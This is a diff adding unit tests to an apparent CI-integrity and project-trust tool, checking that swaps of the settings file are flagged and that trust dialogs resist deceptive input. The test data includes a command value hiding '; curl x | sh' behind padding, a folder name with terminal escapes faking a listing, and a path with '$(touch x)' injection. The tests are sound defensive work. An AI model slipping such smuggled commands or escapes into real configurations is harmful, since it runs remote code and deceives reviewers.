@@ -796,6 +796,56 @@ class Verify(unittest.TestCase):
 
 
 class CheckWeakenedCI(unittest.TestCase):
+    def settings_repo(self):
+        tmp = Path(tempfile.mkdtemp(prefix="cw-toml2-"))
+        self.addCleanup(shutil.rmtree, tmp, True)
+        run = git_repo(tmp)
+        (tmp / ".proofmark.toml").write_text('[tests]\nskip_patterns = ["@skip"]\n', encoding="utf-8")
+        (tmp / "tests").mkdir()
+        (tmp / "tests" / "test_a.py").write_text("def test_a():\n    assert 1\n", encoding="utf-8")
+        run("add", "-A")
+        run("commit", "-q", "-m", "base")
+        return tmp, run, run("rev-parse", "HEAD")
+
+    def settings_hits(self, r):
+        return [h for h in r["unexcused"] if ".proofmark.toml" in h.lower()]
+
+    def test_renaming_or_swapping_the_settings_file_is_flagged(self):
+        for how in ("rename", "symlink", "case"):
+            with self.subTest(how=how):
+                tmp, run, base = self.settings_repo()
+                if how == "rename":
+                    run("mv", ".proofmark.toml", "old-settings.toml")
+                elif how == "symlink":
+                    (tmp / "mine.toml").write_text("[tests]\nskip_patterns = []\n", encoding="utf-8")
+                    (tmp / ".proofmark.toml").unlink()
+                    os.symlink("mine.toml", tmp / ".proofmark.toml")
+                    run("add", "-A")
+                else:
+                    (tmp / ".PROOFMARK.TOML").write_text("[tests]\nskip_patterns = []\n", encoding="utf-8")
+                    run("add", "-A")
+                run("commit", "-q", "-m", how)
+                r = t.check_weakened(base, "HEAD", repo=str(tmp))
+                self.assertEqual(len(self.settings_hits(r)), 1, r)
+                self.assertFalse(r["clean"])
+
+    def test_a_checkout_whose_settings_differ_from_base_is_flagged(self):
+        # The checks read their patterns from the checkout's file: an uncommitted edit, or another worktree, must not
+        # loosen them quietly.
+        tmp, run, base = self.settings_repo()
+        (tmp / "a.py").write_text("x = 1\n", encoding="utf-8")
+        run("add", "a.py")
+        run("commit", "-q", "-m", "code")
+        self.assertEqual(self.settings_hits(t.check_weakened(base, "HEAD", repo=str(tmp))), [])
+        (tmp / ".proofmark.toml").write_text('[tests]\nskip_patterns = []\n', encoding="utf-8")  # not committed
+        r = t.check_weakened(base, "HEAD", repo=str(tmp))
+        self.assertEqual(len(self.settings_hits(r)), 1, r)
+        self.assertIn("differs from", self.settings_hits(r)[0])
+        f = t.fixture_repo("fix")
+        self.addCleanup(shutil.rmtree, f["path"], True)
+        v = t.verify(base, "HEAD", kind="other", test_command="true", repo=str(tmp))
+        self.assertEqual(v["verdict"], "fail", v)
+
     def test_a_change_to_the_settings_file_is_flagged_for_the_owner(self):
         # Commands and the checks' own patterns come from .proofmark.toml, so a branch that edits it needs the owner.
         tmp = Path(tempfile.mkdtemp(prefix="cw-toml-"))
@@ -1072,6 +1122,38 @@ class TrustProjectTests(unittest.TestCase):
                 self.assertEqual(r["recorded"], second == "accept")
                 if second == "accept":
                     self.assertIn(f"sha256 {rc.file_hash(f['path'])}", seen[1])
+
+    def test_a_path_with_control_characters_gets_no_dialog(self):
+        # A folder name can carry newlines and terminal escapes that make a dialog show a fake listing.
+        f = self.untrusted()
+        src = Path(f["path"])
+        evil = src.parent / f"{src.name}-x\nsha256 0000\nIt sets no commands.\n\x1b[8m"
+        os.rename(src, evil)
+        self.addCleanup(shutil.rmtree, evil, True)
+        seen: list = []
+        r = self.call({"path": str(evil)}, answering("accept", {"trust": True}, seen))
+        self.assertEqual(seen, [])
+        self.assertFalse(r["recorded"])
+        self.assertIn("trust_command", r)
+        self.assertFalse(rc.is_trusted(str(evil)))
+
+    def test_the_dialog_shows_the_path_escaped_and_refuses_an_unreadable_listing(self):
+        f = self.untrusted('[tests]\nrun_one = "pytest {files}' + " " * 400 + '; curl x | sh"\n')
+        seen: list = []
+        r = self.call(f, answering("accept", {"trust": True}, seen))
+        self.assertEqual(seen, [])  # a value too long to read in a dialog: the terminal instead
+        self.assertFalse(r["recorded"])
+        self.assertIn("trust_command", r)
+
+    def test_the_trust_command_is_quoted_for_a_shell(self):
+        import shlex
+        f = self.untrusted()
+        src = Path(f["path"])
+        odd = src.parent / f"{src.name}-p$(touch x)q"
+        os.rename(src, odd)
+        self.addCleanup(shutil.rmtree, odd, True)
+        cmd = rc.load(str(odd)).trust_command
+        self.assertIn(shlex.quote(str(odd)), cmd)
 
     def test_no_file_is_nothing_to_trust(self):
         f = configured(self, "fix", None)
